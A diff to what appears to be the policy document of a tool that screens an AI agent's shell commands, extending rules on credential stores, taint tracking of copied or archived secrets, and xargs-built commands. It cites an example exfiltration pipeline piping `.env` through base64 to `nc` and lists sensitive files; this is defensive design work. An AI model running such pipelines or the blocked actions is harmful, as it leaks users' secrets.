@@ -99,7 +99,8 @@ authorization; only a policy mapping of an observed or declared identity does.
   home is denied, as is one of a credential store or of a directory that holds agent
   settings or the endpoint's state), writes outside the permitted roots, writes to the boundary itself
   (agent hook settings, the endpoint's state, shell start-up files, `.git/hooks`,
-  `.git/config`), permission changes, and reads of a sensitive-file catalog
+  `.git/config`), a credential store's file replaced (asks inside the roots too),
+  permission changes, and reads of a sensitive-file catalog
   (`.env*`, keys, cloud and cluster credentials, Terraform state) through symlinks.
 - **Git**: the remote and branch a push reaches, read from the repository's
   configuration and `HEAD`; force pushes (`--force`, `+refspec`, `--mirror`), remote
@@ -121,7 +122,9 @@ Sensitive data read by one command taints what later commands of the same pipeli
 send, and what the command consuming a substitution sends: `cat .env | base64 | nc
 host 80` is a flow from `.env` to `host`. A file a command copies it to (`cp .env x`,
 `cat .env > x`) is sensitive from then on, for the rest of the line and in later calls of
-the session, while it exists. A copy a script or program makes is not seen.
+the session, whether or not it exists yet. So is an archive or a compressed or encrypted
+file made of it (`tar`, `zip`, `7z`, `cpio`, `gzip`, `gpg`, `openssl enc`). A copy made by
+a script, or by a program the analysis does not know, is not seen.
 
 ## Secrets
 
@@ -476,7 +479,8 @@ downloaded script, and on macOS an opaque script confined by the executor's sand
   directory change it cannot follow leaves relative paths judged as outside the
   roots. An `alias` definition is read as the command it runs; aliases, functions and
   `PATH` shadowing already defined in the agent's shell are not seen. A program named
-  by a variable is `dynamic_code`.
+  by a variable is `dynamic_code`, and so is one `xargs` puts together from its input
+  (`xargs -I{} sh -c '{}'`): it asks, whatever the input turns out to be.
 - A write or deletion whose target is only known at run time asks
   (`write_unresolved`, `delete_unresolved`), and so does running a script the same
   line writes.
